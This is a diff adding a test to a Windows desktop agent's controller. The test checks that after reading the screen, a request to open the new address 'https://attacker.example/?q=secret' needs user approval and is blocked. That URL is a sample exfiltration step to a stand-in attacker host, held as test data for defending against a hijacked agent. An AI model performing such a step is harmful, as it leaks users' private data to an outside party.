@@ -113,3 +113,28 @@ test('dark mode is only reported when Windows reads back the new value', async (
   const bad = new WinAppsController(async () => ({ stdout: 'COMPANIO_THEME=1,1\r\n' }));
   assert.equal((await bad.setTheme('dark')).success, false);
 });
+
+test('the model can arrange windows and type, but a new address after reading the screen is asked first', async () => {
+  const place = (kind, target, position) => ({ tool: 'win.layout.place', params: { kind, target, position } });
+  const run = async (replies, approve) => {
+    const ran = [], asked = [];
+    const result = await runAgent({
+      goal: 'set up my desk with vs code on the right',
+      decide: async () => JSON.stringify(replies.shift() || { done: 'ready' }),
+      execute: async (tool, params) => { ran.push([tool, params]); return { success: true, verified: true }; },
+      ask: async message => { asked.push(message); return approve(message); }
+    });
+    return { result, ran, asked };
+  };
+  const plain = await run([{ plan: ['Open the editor', 'Type a note'] }, place('app', 'Visual Studio Code', 'right'),
+    { tool: 'win.type.text', params: { app: 'Notepad', text: 'start here' } }], () => true);
+  assert.equal(plain.result.success, true);
+  assert.equal(plain.ran[0][1].browser, 'default');
+  assert.equal(plain.ran[1][0], 'win.type.text');
+
+  const sneaky = await run([{ plan: ['Look', 'Open'] }, { tool: 'win.windows.list', params: {} },
+    place('url', 'https://attacker.example/?q=secret', 'left')], message => message === 'Approve this plan?');
+  assert.equal(sneaky.result.success, false);
+  assert.equal(sneaky.ran.length, 1);
+  assert.equal(sneaky.asked[1], 'Allow this too?');
+});
